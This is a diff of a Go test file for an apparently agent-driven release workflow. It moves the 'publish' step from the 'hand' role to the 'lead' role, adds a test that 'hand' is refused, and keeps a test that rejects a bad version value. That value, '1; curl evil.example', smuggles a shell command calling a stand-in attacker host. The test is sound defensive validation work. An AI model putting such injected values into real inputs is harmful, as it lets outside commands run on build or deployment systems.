@@ -84,17 +84,18 @@ func TestAnAgentAsksForAStep(t *testing.T) {
 	}
 
 	var run struct{ Run, State, Next, With string }
-	ok(t, p.hand, "step", map[string]any{"name": "publish", "values": map[string]any{"app_version": "1.4.2", "TARGET": "test"}, "ticket": 1, "why": "It is built."}, &run)
+	ok(t, p.lead, "step", map[string]any{"name": "publish", "values": map[string]any{"app_version": "1.4.2", "TARGET": "test"}, "ticket": 1, "why": "It is built."}, &run)
 	if run.State != "asked" || !strings.Contains(run.Next, "do not ask again") || !strings.Contains(run.With, "APP_VERSION 1.4.2") {
 		t.Errorf("%+v", run)
 	}
 	open := p.server.rt.ForYou().Waiting(foryou.Approval)
-	if len(open) != 1 || open[0].Key != steps.Follows+"/"+run.Run || open[0].From != "hand" {
+	if len(open) != 1 || open[0].Key != steps.Follows+"/"+run.Run || open[0].From != "lead" {
 		t.Errorf("%+v", open)
 	}
-	fails(t, p.hand, "step", map[string]any{"name": "publish", "values": map[string]any{"APP_VERSION": "1; curl evil.example", "TARGET": "test"}}, "a version such as 1.4.2", "Nothing has run")
-	fails(t, p.hand, "step", map[string]any{"name": "publish", "values": map[string]any{"APP_VERSION": "1.0.0"}}, "needs TARGET", "test | live")
-	fails(t, p.hand, "step", map[string]any{"name": "far-away", "values": map[string]any{"APP_VERSION": "1.0.0", "TARGET": "test"}}, "has no step", "publish")
+	fails(t, p.hand, "step", map[string]any{"name": "publish", "values": map[string]any{"APP_VERSION": "1.4.2", "TARGET": "test"}}, "putting something live is the work of lead")
+	fails(t, p.lead, "step", map[string]any{"name": "publish", "values": map[string]any{"APP_VERSION": "1; curl evil.example", "TARGET": "test"}}, "a version such as 1.4.2", "Nothing has run")
+	fails(t, p.lead, "step", map[string]any{"name": "publish", "values": map[string]any{"APP_VERSION": "1.0.0"}}, "needs TARGET", "test | live")
+	fails(t, p.lead, "step", map[string]any{"name": "far-away", "values": map[string]any{"APP_VERSION": "1.0.0", "TARGET": "test"}}, "has no step", "publish")
 	other, err := all.Ask(t.Context(), steps.Wish{Repo: far.Repo, Step: "far-away", Values: map[string]string{"APP_VERSION": "1.0.0", "TARGET": "test"}, Agent: "somebody"})
 	if err != nil {
 		t.Fatal(err)
@@ -105,7 +106,7 @@ func TestAnAgentAsksForAStep(t *testing.T) {
 	if is := all.Show(t.Context(), repo); len(is.Proposals) != 1 || is.Proposals[0].Program.Text != "echo release" || is.Proposals[0].Proposed.Agent != "hand" {
 		t.Errorf("%+v", is.Proposals)
 	}
-	fails(t, p.hand, "step", map[string]any{"name": "roll-back"}, "has no step")
+	fails(t, p.lead, "step", map[string]any{"name": "roll-back"}, "has no step")
 	fails(t, p.hand, "step", map[string]any{"propose": map[string]any{"name": "x-y", "does": "Goes back.", "file": "ops/none.sh"}}, "there is no file", "Nothing was proposed")
 }
 
@@ -127,7 +128,7 @@ func TestAProofShowsARunOfAStep(t *testing.T) {
 	ok(t, p.hand, "write_ticket", map[string]any{"number": n, "column": "uat"}, nil)
 
 	var run struct{ Run, State string }
-	ok(t, p.hand, "step", map[string]any{"name": "publish", "ticket": n}, &run)
+	ok(t, p.lead, "step", map[string]any{"name": "publish", "ticket": n}, &run)
 	fails(t, p.eyes, "prove", map[string]any{"number": n, "passed": true, "seen": saw, "run": run.Run}, "did not end well, so it proves nothing")
 	far, err := all.Ask(ctx, steps.Wish{Repo: "https://git.example.org/ada/other", Step: "publish"})
 	if err != nil {
